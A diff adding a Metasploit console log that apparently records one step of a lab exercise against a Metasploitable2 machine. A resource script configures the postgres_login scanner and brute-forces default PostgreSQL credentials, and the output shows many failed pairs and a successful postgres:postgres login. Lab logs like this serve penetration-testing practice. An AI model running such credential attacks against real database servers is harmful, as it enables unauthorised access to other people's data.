@@ -1,0 +1,56 @@
+[1m[34m[*][0m Processing /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc for ERB directives.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> setg ConsoleLogging true
+[0mConsole logging is now enabled.
+ConsoleLogging => true
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> spool /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/B10_postgres_blank.log
+[0m[1m[34m[*][0m Spooling to file /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/B10_postgres_blank.log...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> use auxiliary/scanner/postgres/postgres_login
+[0m[1m[34m[*][0m New in Metasploit 6.4 - The [32mCreateSession[0m option within this module can open an interactive session
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> set RHOSTS 192.168.153.136
+[0mRHOSTS => 192.168.153.136
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> set RPORT 5432
+[0mRPORT => 5432
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> set STOP_ON_SUCCESS false
+[0mSTOP_ON_SUCCESS => false
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> set VERBOSE true
+[0mVERBOSE => true
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> set THREADS 4
+[0mTHREADS => 4
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> set USERNAME postgres
+[0mUSERNAME => postgres
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> set BLANK_PASSWORDS true
+[0mBLANK_PASSWORDS => true
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> run
+[0m[1m[33m[!][0m No active DB -- Credential data will not be saved!
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: postgres:@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: postgres:@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: postgres:tiger@template1 (Incorrect: Invalid username or password)
+[1m[32m[+][0m 192.168.153.136:5432 - Login Successful: postgres:postgres@template1
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: :@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: :@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: :tiger@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: :postgres@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: :password@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: :admin@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: scott:@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: scott:@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: scott:tiger@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: scott:postgres@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: scott:password@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: scott:admin@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:tiger@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:postgres@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:password@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:admin@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:admin@template1 (Incorrect: Invalid username or password)
+[1m[31m[-][0m 192.168.153.136:5432 - LOGIN FAILED: admin:password@template1 (Incorrect: Invalid username or password)
+[1m[34m[*][0m Scanned 1 of 1 hosts (100% complete)
+[1m[34m[*][0m Bruteforce completed, 1 credential was successful.
+[1m[34m[*][0m You can open a Postgres session with these credentials and [32mCreateSession[0m set to true
+[1m[34m[*][0m Auxiliary module execution completed
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> spool off
+[0m[1m[34m[*][0m Spooling is now disabled
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B10_postgres_blank.rc)> exit -y
+[0m
